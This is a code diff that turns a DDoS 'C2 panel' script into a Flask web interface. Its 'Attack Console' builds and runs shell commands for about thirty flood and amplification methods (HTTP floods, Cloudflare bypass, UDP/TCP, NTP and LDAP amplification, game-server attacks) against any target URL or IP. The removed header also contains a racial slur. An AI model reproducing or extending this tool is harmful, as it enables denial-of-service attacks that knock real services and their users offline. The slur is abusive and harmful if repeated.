@@ -1,323 +1,413 @@
-######################################
-# DarkNet Cyber Force BD Made by DCFBD #
-# COPY = NIGGER                      #
-######################################
+##############################
+# DCFBD C2 Web Panel v2.2    #
+# Py3.8+ & GitBash Compatible#
+##############################
 
-import socket
-import os
-import requests
-import random
-import getpass
-import time
-import sys
+import os, sys, time, webbrowser, subprocess, threading
+from queue import Queue
+from flask import Flask, render_template_string, request, jsonify, Response
 
-def clear():
-    os.system('cls' if os.name == 'nt' else 'clear')
+app = Flask(__name__)
 
-try:
-    proxys = open('proxies.txt').readlines()
-    bots = len(proxys)
-except:
-    bots = 0
+# ---------- LOG SYSTEM ----------
+log_queue = Queue()
 
-def si():
-    print('\x1b[38;2;0;255;255m[ DCFBD ] | Welcome to DarkNet Cyber Force BD! | Owner: DCFBD | Update v1.1\x1b[0m\n')
-
-def tools():
-    clear()
-    si()
-    print('''
-                                \x1b[38;2;0;212;14m╔═══════════════╗
-                                \x1b[38;2;0;212;14m║     \x1b[38;2;0;255;255mTools     \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╔═══════════════╩══════╦════════╩═══════════════╗
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255mgeoip               \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255mreverse-dns           \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255mreverseip           \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255m<empty>               \x1b[38;2;0;212;14m║  
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255msubnet-lookup       \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255m<empty>               \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255masn-lookup          \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255m<empty>               \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255mdns-lookup          \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255m<empty>               \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╚══════════════════════╩════════════════════════╝\x1b[0m
-''')
+def log(msg, level="info"):
+    ts = time.strftime("%H:%M:%S")
+    color = {
+        "info": "#e0e0e0",   # Light grey
+        "success": "#ffcc00", # Yellow
+        "error": "#ff3333",   # Red
+        "warn": "#ff8800",    # Orange
+    }.get(level, "#e0e0e0")
     
-def banners():
-    clear()
-    si()
-    print('''
-                                \x1b[38;2;0;212;14m╔═══════════════╗
-                                \x1b[38;2;0;212;14m║     \x1b[38;2;0;255;255mBanners   \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╔═══════════════╩══════╦════════╩═══════════════╗
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255mtroll               \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255m<empty>               \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255mpikachu             \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255m<empty>               \x1b[38;2;0;212;14m║  
-                \x1b[38;2;0;212;14m╚══════════════════════╩════════════════════════╝\x1b[0m
-''')
+    entry = f'<div style="margin-bottom: 4px;"><span style="color:{color}">[{ts}]</span> {msg}</div>'
+    log_queue.put(entry)
+    print(f"[{ts}] {msg}")
 
-def rules():
-    clear()
-    si()
-    print('''
-                                \x1b[38;2;0;212;14m╔═══════════════╗
-                                \x1b[38;2;0;212;14m║     \x1b[38;2;0;255;255mRules     \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╔═══════════════╩═══════════════╩═══════════════╗
-                \x1b[38;2;0;212;14m║ \x1b[38;2;0;255;255m2. Do not attack .gov/.gob/.edu/.mil domains  \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m║ \x1b[38;2;0;255;255m4. Only attack stress testing servers         \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m║ \x1b[38;2;0;255;255m5. Don't skid the panel                       \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m║ \x1b[38;2;0;255;255m6. Give a star to the github repository       \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╚═══════════════════════════════════════════════╝\x1b[0m
-''')
+def log_stream():
+    while True:
+        try:
+            msg = log_queue.get(timeout=30)
+        except:
+            yield "data: \n\n"   # heartbeat
+            continue
+        yield f"data: {msg}\n\n"
 
-def ports():
-    clear()
-    si()
-    print('''
-                                \x1b[38;2;0;212;14m╔═══════════════╗
-                                \x1b[38;2;0;212;14m║     \x1b[38;2;0;255;255mPorts     \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╔═══════════════╩═══════════════╩═══════════════╗
-                \x1b[38;2;0;212;14m║ \x1b[38;2;0;212;14m21 - \x1b[38;2;0;255;255mSFTP       \x1b[38;2;0;212;14m80   - \x1b[38;2;0;255;255mHTTP              \x1b[38;2;0;212;14m║   
-                \x1b[38;2;0;212;14m║ \x1b[38;2;0;212;14m22 - \x1b[38;2;0;255;255mSSH        \x1b[38;2;0;212;14m443  - \x1b[38;2;0;255;255mHTTPS             \x1b[38;2;0;212;14m║   
-                \x1b[38;2;0;212;14m║ \x1b[38;2;0;212;14m53 - \x1b[38;2;0;255;255mDNS        \x1b[38;2;0;212;14m25565- \x1b[38;2;0;255;255mMINECRAFT         \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╚═══════════════════════════════════════════════╝\x1b[0m
-''')
-
-def special():
-    clear()
-    si()
-    print('''
-                                \x1b[38;2;0;212;14m╔═══════════════╗
-                                \x1b[38;2;0;212;14m║    \x1b[38;2;0;255;255mSpecial    \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╔═══════════════╩══════╦════════╩═══════════════╗
-                \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255mstress              \x1b[38;2;0;212;14m║  \x1b[38;2;0;255;255m<empty>               \x1b[38;2;0;212;14m║
-                \x1b[38;2;0;212;14m╚══════════════════════╩════════════════════════╝\x1b[0m
-''')
+# ---------- COMMAND BUILDER ----------
+def build_command(method, args):
+    m = method.lower()
+    target = args.get("target", "").strip()
+    type_arg = args.get("type", "GET").strip()
     
-def layer7():
-    clear()
-    si()
-    print('''
-                              \x1b[38;2;0;212;14m╔═══════════════╗
-                              \x1b[38;2;0;212;14m║    \x1b[38;2;0;255;255mLayer 7    \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m╔══════════════╩════════╦══════╩══════════════╗
-               \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mhttp-raw            \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mcrash             \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mhttp-socket         \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mhttpflood         \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mcf-bypass           \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mslow              \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m╚═══════════════════════╩═════════════════════╝\x1b[0m
-''')
+    # Basic sanitize
+    target = target.replace(";", "").replace("|", "").replace("&", "")
+    type_arg = type_arg.replace(";", "").replace("|", "").replace("&", "")
 
-def layer4():
-    clear()
-    si()
-    print('''
-                              \x1b[38;2;0;212;14m╔═══════════════╗
-                              \x1b[38;2;0;212;14m║    \x1b[38;2;0;255;255mLayer 4    \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m╔══════════════╩════════╦══════╩══════════════╗
-               \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mudp                 \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mtcp               \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mstd                 \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mdestroy           \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m╚═══════════════════════╩═════════════════════╝\x1b[0m
-''')
+    # Defaults for internal commands
+    t = "60"
+    threads = "500"
+    
+    # LAYER 7
+    if m == "crash":       return [f"go run Hulk.go -site {target} -data {type_arg}"]
+    if m == "httpflood":   return [f"go run httpflood.go {target} {threads} {type_arg.lower()} {t} nil"]
+    if m == "http-raw":    return [f"node HTTP-RAW {target} {t}"]
+    if m == "http-socket": return [f"node HTTP-SOCKET {target} {threads} {t}"]
+    if m == "http-rand":   return [f"node HTTP-RAND.js {target} {t}"]
+    if m == "overflow":    return [f"./OVERFLOW {target} {type_arg} {threads}"]
+    if m == "cf-bypass":   return [f"node cf.js {target} {t} {threads}"]
+    if m == "cf-socket":   return ["python3 bypass.py"]
+    if m == "cf-pro":      return ["python3 cf-pro.py"]
+    if m == "uambypass":   return [f"node uambypass.js {target} {t} {threads} http.txt"]
+    if m == "hyper":       return [f"node hyper.js {target} {t}"]
+    if m == "slow":        return [f"node slow.js {target} {t}"]
+    if m == "https-spoof": return [f"python3 https-spoof.py {target} {t} {threads}"]
+    if m == "ovh-beam":    return [f"./OVH-BEAM {type_arg} {target} {t} 1024"]
+    if m == "ovh-raw":     return [f"./ovh-raw {type_arg} {target} {t} {threads}"]
 
-def amp_games():
-    clear()
-    si()
-    print('''
-                              \x1b[38;2;0;212;14m╔═══════════════╗
-                              \x1b[38;2;0;212;14m║\x1b[38;2;0;255;255m AMP's \x1b[38;2;0;212;14m/ \x1b[38;2;0;255;255mGames \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m╔══════════════╩════════╦══════╩══════════════╗
-               \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255mminecraft           \x1b[38;2;0;212;14m║   \x1b[38;2;0;255;255msamp              \x1b[38;2;0;212;14m║
-               \x1b[38;2;0;212;14m╚═══════════════════════╩═════════════════════╝\x1b[0m
-''')
+    # LAYER 4
+    if m == "udp":        return [f"python2 udp.py {target} {type_arg} 0 0"]
+    if m == "udpbypass":  return [f"./UDPBYPASS {target} {type_arg}"]
+    if m == "std":        return [f"./STD-NOSPOOF {target} {type_arg}"]
+    if m == "stdv2":      return [f"./std {target} {type_arg}"]
+    if m == "flux":       return [f"./flux {target} {type_arg} {threads} 0"]
+    if m == "slowloris":  return [f"./slowloris {target} {type_arg}"]
+    if m == "tcp":        return [f"./100UP-TCP {type_arg} {target} {threads} {t}"] 
+    if m == "nfo-killer": return [f"./nfo-killer {target} {type_arg} {threads} -1 {t}"]
+    if m == "god":        return [f"perl god.pl {target} {type_arg} 65500 {t}"]
+    if m == "destroy":    return [f"perl destroy.pl {target} {type_arg} 65500 {t}"]
+    if m == "home":       return [f"perl home.pl {target} {type_arg} 65500 {t}"]
 
-def menu():
-    sys.stdout.write(f"\x1b]2;DarkNet Cyber Force BD C2 --> Stars: [{bots}] | Online Users: [1]\x07")
-    clear()
-    print('\x1b[38;2;0;255;255m[ DCFBD ] | Welcome to DarkNet Cyber Force BD! | Owner: DCFBD | Update v1.1\x1b[0m\n')
-    print("""
-                    \x1b[38;2;0;255;255m██████╗  ██████╗███████╗██████╗ ██████╗ 
-                    \x1b[38;2;0;212;14m██╔══██╗██╔════╝██╔════╝██╔══██╗██╔══██╗
-                    \x1b[38;2;0;186;45m██║  ██║██║     █████╗  ██████╔╝██║  ██║
-                    \x1b[38;2;0;150;88m██║  ██║██║     ██╔══╝  ██╔══██╗██║  ██║
-                    \x1b[38;2;0;113;133m██████╔╝╚██████╗██║     ██████╔╝██████╔╝\x1b[0m
+    # AMP / GAMES
+    if m == "samp":       return [f"python2 samp.py {target} {type_arg}"]
+    if m == "ldap":       return [f"./ldap {target} {type_arg} {threads} -1 {t}"]
+    if m == "minecraft":  return [f"./MINECRAFT-SLAM {target} {type_arg} {threads} {t}"]
+    if m == "ovh-amp":    return [f"./OVH-AMP {target} {type_arg}"]
+    if m == "ntp":        return [f"./ntp {target} {type_arg} ntp.txt {threads} {t}"]
 
-                \x1b[38;2;0;212;14m╔═══════════════════════════════════════════╗
-                \x1b[38;2;0;212;14m║      DarkNet Cyber Force BD Panel         ║
-                \x1b[38;2;0;212;14m║      DCFBD DDoS Panel 2026                ║
-                \x1b[38;2;0;212;14m╚═══════════════════════════════════════════╝
-                    \x1b[38;2;0;212;14m╔═════════════════════════════════════╗
-                    \x1b[38;2;0;212;14m║ github.com/darknetcyberforcebddcfbd ║
-                    \x1b[38;2;0;212;14m╚═════════════════════════════════════╝
-                \x1b[38;2;0;212;14m╔═══════════════════════════════════════════╗
-                \x1b[38;2;0;212;14m║   Type help to see all the commands.      ║
-                \x1b[38;2;0;212;14m╚═══════════════════════════════════════════╝\x1b[0m
-""")
+    return None
 
+# ---------- RUNNER ----------
+def run_attack(method, args, cmd):
+    log(f"Starting {method.upper()} on {args.get('target')}", "warn")
+    for single in cmd:
+        log(f"CMD: {single}", "info")
+        try:
+            # shell=True is required for go/perl/node commands to work natively
+            proc = subprocess.Popen(single, shell=True,
+                                    stdout=subprocess.PIPE,
+                                    stderr=subprocess.STDOUT,
+                                    text=True, bufsize=1)
+            count = 0
+            for line in proc.stdout:
+                if line.strip():
+                    log(f"  {line.strip()}", "info")
+                count += 1
+                if count > 50: # limit output to prevent browser crash
+                    proc.terminate()
+                    break
+            proc.wait()
+            log(f"Finished {method.upper()}", "success")
+        except Exception as e:
+            log(f"Error: {e}", "error")
+
+# ---------- WEB UI ----------
+HTML = r"""
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DCFBD C2 Panel</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+  
+  body {
+    background-color: #050505;
+    color: #d4d4d4;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    padding: 15px;
+  }
+
+  header {
+    text-align: center;
+    margin-bottom: 20px;
+    padding: 15px;
+    background: rgba(20, 20, 20, 0.4);
+    backdrop-filter: blur(10px);
+    -webkit-backdrop-filter: blur(10px);
+    border: 1px solid rgba(255, 255, 255, 0.05);
+    border-radius: 12px;
+    box-shadow: 0 4px 30px rgba(0, 0, 0, 0.5);
+  }
+
+  header h1 {
+    font-size: 20px;
+    color: #ffcc00;
+    letter-spacing: 2px;
+    text-shadow: 0 0 10px rgba(255, 204, 0, 0.3);
+  }
+
+  .main-container {
+    display: flex;
+    flex-direction: column;
+    gap: 15px;
+    max-width: 600px;
+    margin: 0 auto;
+    width: 100%;
+  }
+
+  .glass-panel {
+    background: rgba(25, 25, 25, 0.5);
+    backdrop-filter: blur(12px);
+    -webkit-backdrop-filter: blur(12px);
+    border: 1px solid rgba(255, 255, 255, 0.08);
+    border-radius: 12px;
+    padding: 20px;
+    box-shadow: 0 4px 30px rgba(0, 0, 0, 0.6);
+  }
+
+  h2 {
+    font-size: 12px;
+    color: #ff3333;
+    letter-spacing: 2px;
+    margin-bottom: 15px;
+    text-transform: uppercase;
+    border-bottom: 1px solid rgba(255, 51, 51, 0.2);
+    padding-bottom: 5px;
+  }
+
+  label {
+    display: block;
+    font-size: 12px;
+    color: #aaaaaa;
+    margin-bottom: 6px;
+  }
+
+  input, select {
+    width: 100%;
+    background: rgba(0, 0, 0, 0.4);
+    border: 1px solid rgba(255, 255, 255, 0.1);
+    color: #ffffff;
+    padding: 12px;
+    font-size: 14px;
+    border-radius: 8px;
+    outline: none;
+    transition: all 0.3s ease;
+    margin-bottom: 15px;
+    appearance: none;
+  }
+
+  select {
+    background-image: url("data:image/svg+xml;charset=US-ASCII,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20width%3D%22292.4%22%20height%3D%22292.4%22%3E%3Cpath%20fill%3D%22%23ff3333%22%20d%3D%22M287%2069.4a17.6%2017.6%200%200%200-13-5.4H18.4c-5%200-9.3%201.8-12.9%205.4A17.6%2017.6%200%200%200%200%2082.2c0%205%201.8%209.3%205.4%2012.9l128%20127.9c3.6%203.6%207.8%205.4%2012.8%205.4s9.2-1.8%2012.8-5.4L287%2095c3.5-3.5%205.4-7.8%205.4-12.8%200-5-1.9-9.2-5.5-12.8z%22%2F%3E%3C%2Fsvg%3E");
+    background-repeat: no-repeat;
+    background-position: right 15px top 50%;
+    background-size: 10px auto;
+  }
+
+  input:focus, select:focus {
+    border-color: #ff3333;
+    box-shadow: 0 0 10px rgba(255, 51, 51, 0.3);
+  }
+
+  button {
+    width: 100%;
+    padding: 15px;
+    background: linear-gradient(135deg, #990000, #ff3333);
+    color: #ffffff;
+    border: 1px solid rgba(255, 255, 255, 0.1);
+    font-weight: bold;
+    font-size: 15px;
+    letter-spacing: 2px;
+    border-radius: 8px;
+    cursor: pointer;
+    transition: all 0.2s ease;
+    text-transform: uppercase;
+    box-shadow: 0 4px 15px rgba(255, 51, 51, 0.3);
+  }
+
+  button:hover {
+    background: linear-gradient(135deg, #ff3333, #ff5555);
+    box-shadow: 0 4px 20px rgba(255, 51, 51, 0.5);
+  }
+
+  button:disabled {
+    background: #333;
+    color: #666;
+    cursor: wait;
+    box-shadow: none;
+  }
+
+  .logs {
+    height: 250px;
+    overflow-y: auto;
+    background: rgba(0, 0, 0, 0.6);
+    border-radius: 8px;
+    padding: 12px;
+    font-family: 'Courier New', Courier, monospace;
+    font-size: 12px;
+    line-height: 1.5;
+    border: 1px solid rgba(255, 51, 51, 0.15);
+  }
+
+  .logs::-webkit-scrollbar { width: 6px; }
+  .logs::-webkit-scrollbar-thumb { background: rgba(255, 51, 51, 0.4); border-radius: 3px; }
+
+</style>
+</head>
+<body>
+
+<header>
+  <h1>DCFBD PANEL</h1>
+</header>
+
+<div class="main-container">
+  
+  <div class="glass-panel">
+    <h2>Attack Console</h2>
+
+    <label>Method</label>
+    <select id="method">
+      <option value="crash">crash</option>
+      <option value="httpflood">httpflood</option>
+      <option value="http-raw">http-raw</option>
+      <option value="http-socket">http-socket</option>
+      <option value="http-rand">http-rand</option>
+      <option value="overflow">overflow</option>
+      <option value="cf-bypass">cf-bypass</option>
+      <option value="cf-socket">cf-socket</option>
+      <option value="cf-pro">cf-pro</option>
+      <option value="uambypass">uambypass</option>
+      <option value="hyper">hyper</option>
+      <option value="slow">slow</option>
+      <option value="https-spoof">https-spoof</option>
+      <option value="ovh-beam">ovh-beam</option>
+      <option value="ovh-raw">ovh-raw</option>
+      <option value="udp">udp</option>
+      <option value="udpbypass">udpbypass</option>
+      <option value="std">std</option>
+      <option value="stdv2">stdv2</option>
+      <option value="flux">flux</option>
+      <option value="slowloris">slowloris</option>
+      <option value="tcp">tcp</option>
+      <option value="nfo-killer">nfo-killer</option>
+      <option value="god">god</option>
+      <option value="destroy">destroy</option>
+      <option value="home">home</option>
+      <option value="samp">samp</option>
+      <option value="ldap">ldap</option>
+      <option value="minecraft">minecraft</option>
+      <option value="ovh-amp">ovh-amp</option>
+      <option value="ntp">ntp</option>
+    </select>
+
+    <label>Target (URL / IP)</label>
+    <input id="target" placeholder="http://target.com or 1.1.1.1" />
+
+    <label>Type (Method / Port)</label>
+    <input id="type" placeholder="GET / POST / 80 / 443" value="GET" />
+
+    <button class="start" id="btn" onclick="startAttack()">START ATTACK</button>
+  </div>
+
+  <div class="glass-panel">
+    <h2>Live Logs</h2>
+    <div class="logs" id="logs"></div>
+  </div>
+
+</div>
+
+<script>
+const logBox = document.getElementById('logs');
+const btn    = document.getElementById('btn');
+
+const es = new EventSource('/stream');
+es.onmessage = (e) => {
+  if (!e.data) return;
+  logBox.innerHTML += e.data;
+  logBox.scrollTop = logBox.scrollHeight;
+};
+
+function startAttack() {
+  const payload = {
+    method: document.getElementById('method').value,
+    target: document.getElementById('target').value,
+    type:   document.getElementById('type').value
+  };
+
+  if(!payload.target) {
+    alert("Please enter a target URL or IP!");
+    return;
+  }
+
+  btn.disabled = true;
+  btn.textContent = 'RUNNING...';
+  
+  fetch('/attack', {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify(payload)
+  })
+  .then(r => r.json())
+  .then(d => {
+    if (!d.ok) alert('Error: ' + d.error);
+  })
+  .finally(() => {
+    setTimeout(() => {
+      btn.disabled = false;
+      btn.textContent = 'START ATTACK';
+    }, 1500);
+  });
+}
+</script>
+</body>
+</html>
+"""
+
+# ---------- ROUTES ----------
+@app.route("/")
+def index():
+    return render_template_string(HTML)
+
+@app.route("/stream")
+def stream():
+    return Response(log_stream(), mimetype="text/event-stream",
+                    headers={"Cache-Control": "no-cache",
+                             "X-Accel-Buffering": "no"})
+
+@app.route("/attack", methods=["POST"])
+def attack():
+    data = request.get_json() or {}
+    method = data.get("method", "").lower()
+    
+    if not method:
+        return jsonify(ok=False, error="No method selected")
+
+    cmd = build_command(method, data)
+    if not cmd:
+        return jsonify(ok=False, error=f"Unknown method: {method}")
+
+    threading.Thread(target=run_attack, args=(method, data, cmd), daemon=True).start()
+    return jsonify(ok=True, cmd=cmd)
+
+# ---------- MAIN ----------
 def main():
-    menu()
-    while(True):
-        cnc = input('\x1b[38;2;0;212;14m╔══[C2@DCFBD]\n╚═══➤ \x1b[0m')
-        if cnc == "layer7" or cnc == "LAYER7" or cnc == "L7" or cnc == "l7":
-            layer7()
-        elif cnc == "layer4" or cnc == "LAYER4" or cnc == "L4" or cnc == "l4":
-            layer4()
-        elif cnc == "amp" or cnc == "AMP" or cnc == "amps/games":
-            amp_games()
-        elif cnc == "special" or cnc == "SPECIAL":
-            special()
-        elif cnc == "rules" or cnc == "RULES":
-            rules()
-        elif cnc == "clear" or cnc == "CLEAR" or cnc == "cls":
-            main()
-        elif cnc == "ports" or cnc == "PORTS":
-            ports()
-        elif cnc == "tools" or cnc == "TOOLS":
-            tools()
-        elif cnc == "banner" or cnc == "BANNERS":
-            banners()
-        elif cnc == "help":
-            print('''
-LAYER7  ► SHOW LAYER7 METHODS
-LAYER4  ► SHOW LAYER4 METHODS
-AMP     ► SHOW AMP METHODS
-SPECIAL ► SHOW SPECIAL METHODS
-BANNERS ► SHOW BANNERS
-RULES   ► RULES PANEL
-PORTS   ► SHOW ALL PORTS
-TOOLS   ► SHOW TOOLS
-CLEAR   ► CLEAR TERMINAL
-            ''')
+    print("""
+    =========================================
+       DCFBD C2 WEB PANEL (Minimal UI)
+    =========================================
+    """)
+    print("  [*] Starting local server...")
+    time.sleep(0.4)
+    url = "http://127.0.0.1:5000"
+    print("  [+] Panel ready -> " + url)
+    print("  [*] Opening in browser...\n")
+    threading.Timer(1.2, lambda: webbrowser.open(url)).start()
+    
+    # use_reloader=False is required for Git Bash to prevent it from opening twice
+    app.run(host="127.0.0.1", port=5000, debug=False, threaded=True, use_reloader=False)
 
-# LAYER 7 METHODS & ATTACK COMMANDS
-        elif "crash" in cnc:
-            try:
-                url = cnc.split()[1]
-                method = cnc.split()[2]
-                os.system(f'go run Hulk.go -site {url} -data {method}')
-            except IndexError:
-                print('Usage: crash <url> METHODS<GET/POST>')
-                print('Example: crash http://example.com GET')
-
-        elif "httpflood" in cnc:
-            try:
-                url = cnc.split()[1]
-                thread = cnc.split()[2]
-                method = cnc.split()[3]
-                time_val = cnc.split()[4]
-                os.system(f'go run httpflood.go {url} {thread} {method} {time_val} nil')
-            except IndexError:
-                print('Usage: httpflood <url> <threads> METHODS<GET/POST> <time>')
-                print('Example: httpflood http://example.com 15000 get 60')
-
-        elif "slow" in cnc:
-            try:
-                url = cnc.split()[1]
-                time_val = cnc.split()[2]
-                os.system(f'node slow.js {url} {time_val}')
-            except IndexError:
-                print('Usage: slow <url> <time>')
-                print('Example: slow http://vailon.com 60')
-
-        elif "http-raw" in cnc:
-            try:
-                url = cnc.split()[1]
-                time_val = cnc.split()[2]
-                os.system(f'node HTTP-RAW {url} {time_val}')
-            except IndexError:
-                print('Usage: http-raw <url> <time>')
-                print('Example: http-raw http://example.com 60')
-
-        elif "http-socket" in cnc:
-            try:
-                url = cnc.split()[1]
-                per = cnc.split()[2]
-                time_val = cnc.split()[3]
-                os.system(f'node HTTP-SOCKET {url} {per} {time_val}')
-            except IndexError:
-                print('Usage: http-socket <url> <per> <time>')
-                print('Example: http-socket http://example.com 5000 60')
-
-        elif "cf-bypass" in cnc:
-            try:
-                url = cnc.split()[1]
-                time_val = cnc.split()[2]
-                thread = cnc.split()[3]
-                os.system(f'node cf.js {url} {time_val} {thread}')
-            except IndexError:
-                print('Usage: cf-bypass <url> <time> <threads>')
-                print('Example: cf-bypass http://example.com 60 1250')
-
-# LAYER 4 METHODS
-        elif "udp" in cnc:
-            try:
-                ip = cnc.split()[1]
-                port = cnc.split()[2]
-                os.system(f'python2 udp.py {ip} {port} 0 0')
-            except IndexError:
-                print('Usage: udp <ip> <port>')
-                print('Example: udp 1.1.1.1 80')
-
-        elif "tcp" in cnc:
-            try:
-                method = cnc.split()[1]
-                ip = cnc.split()[2]
-                port = cnc.split()[3]
-                time_val = cnc.split()[4]
-                conns = cnc.split()[5]
-                os.system(f'./100UP-TCP {method} {ip} {port} {time_val} {conns}')
-            except IndexError:
-                print('Usage: tcp METHODS[GET/POST/HEAD] <ip> <port> <time> <connections>')
-                print('Example: tcp GET 1.1.1.1 80 60 8500')
-
-        elif "std" in cnc:
-            try:
-                ip = cnc.split()[1]
-                port = cnc.split()[2]
-                os.system(f'./STD-NOSPOOF {ip} {port}')
-            except IndexError:
-                print('Usage: std <ip> <port>')
-                print('Example: std 1.1.1.1 80')
-
-        elif "destroy" in cnc:
-            try:
-                ip = cnc.split()[1]
-                port = cnc.split()[2]
-                time_val = cnc.split()[3]
-                os.system(f'perl destroy.pl {ip} {port} 65500 {time_val}')
-            except IndexError:
-                print('Usage: destroy <ip> <port> <time>')
-                print('Example: destroy 1.1.1.1 80 60')
-
-# BANNERS & TOOLS
-        elif "troll" in cnc:
-            print('░░░░░▄▄▄▄▀▀▀▀▀▀▀▀▄▄▄▄▄▄░░░░░░░   ')
-            print('░░░░░█░░░░▒▒▒▒▒▒▒▒▒▒▒▒░░▀▀▄░░░░  ')
-            print('░░░░█░░░▒▒▒▒▒▒░░░░░░░░▒▒▒░░█░░░  ')
-
-        elif "pikachu" in cnc:
-            print('⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣠⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀')
-
-        elif "geoip" in cnc:
-            try:
-                ip = cnc.split()[1]
-                r = requests.get(f'https://api.hackertarget.com/geoip/?q={ip}')
-                print(r.text)
-            except:
-                print('Usage: geoip <ip>')
-
-        else:
-            try:
-                cmmnd = cnc.split()[0]
-                print(f"Command: [ {cmmnd} ] Not Found!")
-            except IndexError:
-                pass
-
-def login():
-    clear()
-    user = "admin"
-    passwd = "admin"
-    username = input("⚡ Username: ")
-    password = getpass.getpass(prompt='⚡ Password: ')
-    if username != user or password != passwd:
-        print("\n⚡ Haizzz, you're so cute...")
-        sys.exit(1)
-    elif username == user and password == passwd:
-        print("⚡ Welcome to DarkNet Cyber Force BD!")
-        time.sleep(0.3)
-        main()
-
-login()
+if __name__ == "__main__":
+    main()
